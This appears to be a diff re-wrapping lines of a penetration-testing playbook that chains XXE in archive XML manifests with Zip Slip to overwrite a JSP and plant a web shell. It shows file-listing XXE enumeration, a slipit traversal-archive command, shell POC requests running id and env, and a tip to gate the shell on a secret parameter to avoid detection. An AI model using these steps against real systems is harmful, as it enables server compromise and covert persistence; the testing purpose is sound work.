@@ -2,11 +2,17 @@
 
 ## Overview
 
-Applications accepting archive-based custom file formats (ZIP, JAR, WAR, APK) containing XML manifests are often vulnerable to compounding weaknesses: XXE in XML parser + path-traversal (Zip Slip) in archive extractor. XXE enumerates server filesystem to locate writable web-accessible paths; Zip Slip overwrites file at that path with web shell → RCE. Java apps particularly susceptible — both vulnerabilities enabled by insecure defaults.
+Applications accepting archive-based custom file formats (ZIP, JAR, WAR, APK)
+containing XML manifests are often vulnerable to compounding weaknesses: XXE in
+XML parser + path-traversal (Zip Slip) in archive extractor. XXE enumerates
+server filesystem to locate writable web-accessible paths; Zip Slip overwrites
+file at that path with web shell → RCE. Java apps particularly susceptible —
+both vulnerabilities enabled by insecure defaults.
 
 ## Indicators of Vulnerability
 
-- App accepts archive uploads (ZIP, JAR, WAR, APK, CPIO, TAR) or custom ZIP-based formats
+- App accepts archive uploads (ZIP, JAR, WAR, APK, CPIO, TAR) or custom
+  ZIP-based formats
 - Uploaded archive extracted server-side before processing
 - App parses XML from within archive (manifests, configs, descriptors)
 - XML parsing results reflected in server response
@@ -20,7 +26,8 @@ Applications accepting archive-based custom file formats (ZIP, JAR, WAR, APK) co
 
 **Phase 1 — Confirm XXE in XML manifest**
 
-Test local file entities before remote (HTTP/FTP). Outbound network connections often blocked; local XXE works even when remote fails.
+Test local file entities before remote (HTTP/FTP). Outbound network connections
+often blocked; local XXE works even when remote fails.
 
 1. Test non-system entity:
 
@@ -66,9 +73,11 @@ Java's `file://` scheme with trailing slash returns directory listing:
 </packageinfo>
 ```
 
-Iterate: `file:///`, `file:///home/`, `file:///home/web/` until web root found. Map discovered JSP files to public URLs:
+Iterate: `file:///`, `file:///home/`, `file:///home/web/` until web root found.
+Map discovered JSP files to public URLs:
 
-- `/home/web/resources/templates/sitemap.jsp` → `https://target.example.com/sitemap`
+- `/home/web/resources/templates/sitemap.jsp` →
+  `https://target.example.com/sitemap`
 
 **Phase 3 — Craft traversal archive**
 
@@ -80,7 +89,8 @@ slipit out.zip webshell.jsp \
     --prefix "home/web/resources/templates/"
 ```
 
-Entry name produced: `../../../../../../home/web/resources/templates/sitemap.jsp`
+Entry name produced:
+`../../../../../../home/web/resources/templates/sitemap.jsp`
 
 **Phase 4 — Web shell payload**
 
@@ -142,17 +152,24 @@ uid=1000(web) gid=1000(web) groups=1000(web)
 
 ## Validation and Impact Demonstration
 
-- CONFIRM: Upload manifest w/ `file:///etc/hosts` entity; confirm contents in response.
-- ESCALATE: Walk filesystem via directory listing XXE to identify JSP file at known URL.
-- EXPLOIT: `slipit` traversal archive targeting discovered JSP. Upload. Java extractor writes shell.
+- CONFIRM: Upload manifest w/ `file:///etc/hosts` entity; confirm contents in
+  response.
+- ESCALATE: Walk filesystem via directory listing XXE to identify JSP file at
+  known URL.
+- EXPLOIT: `slipit` traversal archive targeting discovered JSP. Upload. Java
+  extractor writes shell.
 - POC: `GET /sitemap?secret_param=id`, `GET /sitemap?secret_param=env`
 
-**Severity: P1** — low-privilege upload → server-side RCE via web shell deployment.
+**Severity: P1** — low-privilege upload → server-side RCE via web shell
+deployment.
 
 ## Key Takeaways
 
-- Java apps: XXE enabled by default in XML parsers; no standard safe ZIP extraction → common copy-paste vulnerable patterns.
+- Java apps: XXE enabled by default in XML parsers; no standard safe ZIP
+  extraction → common copy-paste vulnerable patterns.
 - Always test local XXE before concluding absent — outbound HTTP often blocked.
 - Zip Slip spans ZIP, TAR, JAR, WAR, CPIO, APK.
-- XXE provides precise overwrite path, making Zip Slip reliable even w/ non-standard web root.
-- Preserve original file content in shell payload, gate on secret param to avoid detection.
+- XXE provides precise overwrite path, making Zip Slip reliable even w/
+  non-standard web root.
+- Preserve original file content in shell payload, gate on secret param to avoid
+  detection.
